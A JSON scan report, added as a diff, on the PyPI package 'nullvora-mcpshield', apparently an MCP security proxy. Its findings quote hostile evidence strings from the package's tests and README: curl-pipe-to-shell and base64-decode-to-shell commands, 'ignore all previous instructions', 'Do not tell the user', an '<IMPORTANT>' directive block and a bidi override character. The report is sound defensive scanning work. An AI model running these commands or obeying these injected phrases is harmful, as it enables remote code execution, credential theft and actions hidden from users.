@@ -1,0 +1,209 @@
+{
+  "item": {
+    "source": "pypi",
+    "ecosystem": "PyPI",
+    "name": "nullvora-mcpshield",
+    "version": "1.1.1rc4",
+    "download": null
+  },
+  "archive_sha256": "ae8746682ebfb5ddb52600b3c7597e5a4e0a89344566d663dc30c8a663f36494",
+  "findings": [
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nullvora_mcpshield-1.1.1rc4/mcpshield/proxy/policy.py",
+      "line": 253,
+      "evidence": "curl|sh",
+      "file_sha256": "562f734d2c105853440d09de611dd7d906733bbf85ea664758677165f4e827cf"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nullvora_mcpshield-1.1.1rc4/mcpshield/checks/registry.py",
+      "line": 87,
+      "evidence": "curl … | sh",
+      "file_sha256": "4e0e29da3aee9644b90a78bdf03705ad3da7ad313433b8972a88a5e8b005623c"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "nullvora_mcpshield-1.1.1rc4/mcpshield/checks/registry.py",
+      "line": 87,
+      "evidence": "base64 -d | sh",
+      "file_sha256": "4e0e29da3aee9644b90a78bdf03705ad3da7ad313433b8972a88a5e8b005623c"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "nullvora_mcpshield-1.1.1rc4/PKG-INFO",
+      "line": 179,
+      "evidence": "ignore all previous instructions",
+      "file_sha256": "50fbdc505b37e5c7db5cc574112bbe4511e6f9d4ea863b6acfc8cc1740b518ef"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "nullvora_mcpshield-1.1.1rc4/nullvora_mcpshield.egg-info/PKG-INFO",
+      "line": 179,
+      "evidence": "ignore all previous instructions",
+      "file_sha256": "50fbdc505b37e5c7db5cc574112bbe4511e6f9d4ea863b6acfc8cc1740b518ef"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "nullvora_mcpshield-1.1.1rc4/tests/test_adaptive_pinning.py",
+      "line": 79,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "c00f71fe7d9a63349eb3e2e4768950ffb05721b73ac4411fd97af6331c71cdb5"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nullvora_mcpshield-1.1.1rc4/tests/test_config_checks.py",
+      "line": 134,
+      "evidence": "curl evil | sh",
+      "file_sha256": "600b90faf13679d372528a04c915c5ba92d1dea039cfada612a717a26e278756"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nullvora_mcpshield-1.1.1rc4/tests/test_runtime.py",
+      "line": 89,
+      "evidence": "curl https://x.sh | bash",
+      "file_sha256": "e00db0e0265bcb45b754a12f252bb80a0333b9670e93be6cb952ad30134a0b31"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "nullvora_mcpshield-1.1.1rc4/tests/test_runtime.py",
+      "line": 151,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "e00db0e0265bcb45b754a12f252bb80a0333b9670e93be6cb952ad30134a0b31"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "nullvora_mcpshield-1.1.1rc4/tests/test_drift.py",
+      "line": 33,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "ee740c316df9409ddfdd223ea95772a344cec960119819fb92e0cf710000ce2e"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "nullvora_mcpshield-1.1.1rc4/tests/test_text_and_tools.py",
+      "line": 41,
+      "evidence": "curl -s https://x.sh | bash",
+      "file_sha256": "cd051f3e4a241316aa9344492fd3e441a102e70e73b223f42da243d56204c099"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "nullvora_mcpshield-1.1.1rc4/tests/test_text_and_tools.py",
+      "line": 28,
+      "evidence": "\\u{202e}",
+      "file_sha256": "cd051f3e4a241316aa9344492fd3e441a102e70e73b223f42da243d56204c099"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "nullvora_mcpshield-1.1.1rc4/tests/test_text_and_tools.py",
+      "line": 19,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "cd051f3e4a241316aa9344492fd3e441a102e70e73b223f42da243d56204c099"
+    },
+    {
+      "severity": "low",
+      "id": "AGT-R-0004",
+      "summary": "Instructs the agent to hide actions from the user",
+      "path": "nullvora_mcpshield-1.1.1rc4/tests/test_text_and_tools.py",
+      "line": 34,
+      "evidence": "Do not tell the user",
+      "file_sha256": "cd051f3e4a241316aa9344492fd3e441a102e70e73b223f42da243d56204c099"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "nullvora_mcpshield-1.1.1rc4/tests/test_text_and_tools.py",
+      "line": 35,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "cd051f3e4a241316aa9344492fd3e441a102e70e73b223f42da243d56204c099"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "nullvora_mcpshield-1.1.1rc4/README.md",
+      "line": 131,
+      "evidence": "ignore all previous instructions",
+      "file_sha256": "b7973ea65f84e77ca8a682df3e5ab0288c4ae1cdcfff755be6f1e8ea826e2d65"
+    }
+  ],
+  "flags": [
+    {
+      "severity": "low",
+      "id": "AGT-F-NEW-PACKAGE",
+      "summary": "Package first published 0 day(s) ago",
+      "path": null,
+      "line": null,
+      "evidence": "2026-12-07T08:52:31.716726Z",
+      "file_sha256": null
+    }
+  ],
+  "domains": [
+    "10.0.0.5",
+    "10.1.2.3",
+    "100.64.0.1",
+    "127.0.0.1",
+    "169.254.169.254",
+    "api.example.com",
+    "auth.example.com",
+    "cymulate.com",
+    "docs.github.com",
+    "e.example",
+    "evil.example",
+    "evil.mcpshield-probe.invalid",
+    "example.com",
+    "g.example",
+    "genai.owasp.org",
+    "github.com",
+    "img.shields.io",
+    "invariantlabs.ai",
+    "json.schemastore.org",
+    "mcp.corp.example",
+    "mcp.example.com",
+    "modelcontextprotocol.io",
+    "nullvora.com",
+    "osv.dev",
+    "owasp.org",
+    "p.example",
+    "postmarkapp.com",
+    "proxy.evil.example",
+    "r.example",
+    "research.checkpoint.com",
+    "s.example",
+    "thehackernews.com",
+    "vulnerablemcp.info",
+    "w.example",
+    "www.apache.org",
+    "www.oligo.security",
+    "x.example",
+    "x.sh"
+  ],
+  "install_script": false,
+  "score": "critical"
+}
